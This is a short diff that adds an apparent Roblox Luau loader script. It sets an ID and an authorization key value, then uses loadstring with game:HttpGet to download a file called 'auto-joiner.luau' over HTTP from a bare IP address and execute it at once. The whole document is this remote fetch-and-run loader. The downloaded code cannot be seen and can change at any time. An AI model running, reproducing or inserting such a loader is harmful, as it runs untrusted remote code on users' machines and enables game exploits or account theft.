@@ -1,0 +1,3 @@
+ID="3e33efa0-3d2e-4b7b-9309-75e4a2dcd2f7";
+AUTHORIZATION_KEY="$2b$10$.4eh00.gXOT1GDVVLknYn.w/4Yns1bEnqeVmacYkNKBJ2UXMb31T.";
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/auto-joiner.luau"))()
